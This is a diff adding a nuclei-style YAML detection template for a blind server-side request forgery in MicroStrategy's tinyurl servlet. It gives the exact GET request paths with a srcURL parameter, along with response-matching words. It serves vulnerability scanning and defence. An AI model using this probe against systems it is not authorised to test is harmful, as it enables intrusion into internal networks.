@@ -1,0 +1,29 @@
+id: microstrategy-ssrf
+name: MicroStrategy tinyurl - Server-Side Request Forgery (Blind)
+author: organiccrap
+severity: high
+description: Blind server-side (SSRF) request forgery vulnerability on MicroStrategy URL shortener.
+tags:
+- microstrategy
+- ssrf
+- vuln
+- nuclei
+references:
+- https://medium.com/@win3zz/how-i-made-31500-by-submitting-a-bug-to-facebook-d31bb046e204
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /servlet/taskProc?taskId=shortURL&taskEnv=xml&taskContentType=xml&srcURL=https://google.com
+  - /MicroStrategy/servlet/taskProc?taskId=shortURL&taskEnv=xml&taskContentType=xml&srcURL=https://google.com
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - taskResponse
+    - The source URL is not valid
